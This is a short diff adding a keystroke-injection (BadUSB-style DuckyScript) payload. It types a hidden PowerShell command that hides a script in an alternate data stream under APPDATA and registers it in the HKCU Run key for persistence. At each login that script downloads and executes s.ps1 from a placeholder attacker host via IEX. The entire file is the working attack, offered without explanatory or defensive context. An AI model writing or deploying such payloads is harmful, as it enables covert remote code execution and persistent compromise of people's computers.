@@ -1,0 +1,10 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "$p=$env:APPDATA+'\M2';New-Item $p -ItemType Directory
+STRING  -Force|Out-Null;Set-Content ($p+':\s') 'powershell -w hidden -nop -ep bypass -c
+STRING  IEX((New-Object Net.WebClient).DownloadString(''http://#IP#:#PORT#/s.ps1''))';reg add
+STRING  HKCU\Software\Microsoft\Windows\CurrentVersion\Run /v M2 /t REG_SZ /d ('powershell -w hidden
+STRING  -ep bypass -File "'+$p+':\s"') /f"
+ENTER
